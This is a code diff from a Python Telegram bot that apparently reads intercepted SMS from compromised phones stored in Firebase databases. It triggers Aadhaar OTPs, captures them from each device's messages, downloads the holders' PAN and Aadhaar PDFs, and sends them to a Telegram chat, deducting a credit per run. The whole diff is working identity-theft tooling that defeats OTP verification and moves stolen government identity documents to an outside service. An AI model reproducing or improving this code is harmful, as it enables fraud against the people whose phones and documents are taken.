+                                total_pdfs_sent += 1
+                                ok_total += 1
+                                slot["ok"] = True
+                                slot["status"] = f"🟢 Done ({det_res.get('name') or pan_fname})"
+                                slot["done"] = True
+                            await _render_cur()
+                            return
+
+                    # Snapshot known keys BEFORE triggering validateOTP
+                    slot["status"] = "📡 Sending Aadhaar OTP..."
+                    await _render_cur()
+                    known_keys = await fetch_known_msg_keys(http_session, fb_url, cid, dev.get("known_keys"))
+                    ok_init, init_res = await asyncio.to_thread(initiate_epan_otp_for_device, aadhaar_id)
+                    if not ok_init:
+                        async with state_lock:
                             fail_total += 1
-                            all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
-                            done_in_batch += 1
-                        await _refresh_board()
+                            slot["status"] = f"❌ {init_res}"
+                            slot["done"] = True
+                        await _render_cur()
                         return
 
-                    ok, res = await asyncio.to_thread(
-                        execute_pan_pdf_after_details_and_otp,
-                        det_res["id_number"],
-                        det_res.get("ack_num", ""),
-                        otp_val,
-                        mode == "fb_to_adhar_pan_pdfs",
-                    )
+                    epan_sess = init_res["session"]
+                    txn_no = init_res["txn_no"]
+                    try:
+                        slot["status"] = f"⏳ Waiting OTP ({OTP_TIMEOUT}s)..."
+                        await _render_cur()
+                        otp_val = await wait_for_device_otp_30s(
+                            http_session,
+                            fb_url,
+                            cid,
+                            known_keys=known_keys,
+                            timeout_sec=OTP_TIMEOUT,
+                            stop_check=_is_stopped,
+                        )
+                        if not otp_val:
+                            async with state_lock:
+                                fail_total += 1
+                                slot["status"] = "❌ OTP timeout (No SMS)"
+                                slot["done"] = True
+                            await _render_cur()
+                            return
+
+                        slot["status"] = f"🔑 Fetching PDF ({otp_val})..."
+                        await _render_cur()
+                        ok, res = await asyncio.to_thread(
+                            verify_epan_with_session,
+                            epan_sess,
+                            aadhaar_id,
+                            txn_no,
+                            otp_val,
+                            ack_hint,
+                            True,
+                            mode == "fb_to_adhar_pan_pdfs",
+                        )
+                    finally:
+                        _close_epan_session(epan_sess)
+
                     if not ok:
-                        async with board_lock:
+                        async with state_lock:
                             fail_total += 1
-                            all_pairs.append((col_left, f"❌ {res}"))
-                            done_in_batch += 1
-                        await _refresh_board()
+                            slot["status"] = f"❌ {res}"
+                            slot["done"] = True
+                        await _render_cur()
                         return
 
                     pan_fname, pan_bytes = res["pan_pdf"]
                     holder = res.get("name") or det_res.get("name") or pan_fname
-                    send_document(
+                    await asyncio.to_thread(
+                        send_document,
                         chat_id,
                         pan_bytes,
-                        filename=pan_fname,
-                        caption=f"📄 <b>PAN PDF</b> — <code>{html.escape(pan_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
+                        pan_fname,
+                        f"📄 <b>PAN PDF</b> — <code>{html.escape(pan_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
                     )
-                    total_pdfs_sent += 1
 
+                    status_str = f"🟢 Done ({holder})"
                     if mode == "fb_to_adhar_pan_pdfs":
                         adhar_item = res.get("adhar_pdf")
                         if adhar_item:
                             adhar_fname, adhar_bytes = adhar_item
-                            send_document(
+                            await asyncio.to_thread(
+                                send_document,
                                 chat_id,
                                 adhar_bytes,
-                                filename=adhar_fname,
-                                caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(adhar_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
+                                adhar_fname,
+                                f"🪪 <b>Adhar PDF</b> — <code>{html.escape(adhar_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
                             )
                             status_str = f"🟢 Done ({holder} + PDF)"
-                        else:
-                            status_str = f"🟢 Done ({holder})"
-                    else:
-                        status_str = f"🟢 Done ({holder})"
 
-                    async with board_lock:
+                    async with state_lock:
+                        total_pdfs_sent += 1
                         ok_total += 1
-                        all_pairs.append((col_left, status_str))
-                        done_in_batch += 1
-                    await _refresh_board()
+                        slot["ok"] = True
+                        slot["status"] = status_str
+                        slot["done"] = True
+                    await _render_cur()
 
-                await asyncio.gather(
-                    *(_handle_one_device(i, d_item) for i, d_item in enumerate(batch_devices, start=1))
-                )
-                total_devices_processed += len(batch_devices)
-        finally:
-            await otp_session.close()
+                await asyncio.gather(*(_handle_slot(s) for s in slots))
+                total_devices_processed += len(slots)
+                await _render_cur(force=True)
 
-        if total_pdfs_sent > 0:
+        if total_pdfs_sent > 0 or (mode in ("fb_to_adhar", "fb_to_pan_details") and ok_total > 0):
             deduct_credit(chat_id)
 
         if total_devices_processed == 0:
-            edit_message(
+            await asyncio.to_thread(
+                safe_edit_message,
                 chat_id,
                 status_mid,
-                f"<b>{BOT_NAME}</b>\n{DIVIDER}\n❌ <b>No online devices found in configured Firebase DBs.</b>",
-                reply_markup=get_main_keyboard(chat_id),
+                f"<b>{BOT_NAME}</b>\n{DIVIDER}\n❌ <b>No matching online devices found in configured Firebase DBs.</b>\n"
+                f"<i>(Online: {agg_stats['online']}, With SMS: {agg_stats['with_msgs']}, "
+                f"With Phones: {agg_stats['with_phones']}, With 12-digit ID: {agg_stats['with_ids']})</i>",
+                get_main_keyboard(chat_id),
             )
             return
 
-        final_board = _format_two_col_board(
+        if completed_summaries:
+            summary_text = "\n".join(f"• <code>{html.escape(x)}</code>" for x in completed_summaries[:30])
+            if len(completed_summaries) > 30:
+                summary_text += f"\n<i>...and {len(completed_summaries) - 30} more</i>"
+            await asyncio.to_thread(
+                send_message,
+                chat_id,
+                f"<b>{BOT_NAME}</b>\n{DIVIDER}\n✅ <b>Batch Results ({ok_total}/{total_devices_processed} OK):</b>\n\n{summary_text}",
+                get_main_keyboard(chat_id),
+            )
+
+        await board.render(
             last_panel,
-            total_devices_processed,
+            batch_num,
             total_devices_processed,
             ok_total,
             fail_total,
-            all_pairs,
-        )
-        if len(final_board) > 3950:
-            final_board = final_board[:3950] + "\n<i>...truncated</i>"
-
-        edit_message(
-            chat_id,
-            status_mid,
-            final_board,
+            slots,
+            force=True,
             reply_markup=get_main_keyboard(chat_id),
         )
 
     try:
+        if sys.platform.startswith("win"):
+            asyncio.set_event_loop_policy(asyncio.WindowsSelectorEventLoopPolicy())
         asyncio.run(_runner())
     except Exception as e:
-        edit_message(
+        safe_edit_message(
             chat_id,
             status_mid,
             f"<b>{BOT_NAME}</b>\n{DIVIDER}\n❌ <b>Batch Error:</b> {html.escape(str(e))}",
-            reply_markup=get_main_keyboard(chat_id),
+            get_main_keyboard(chat_id),
         )
     finally:
         clear_session(chat_id)
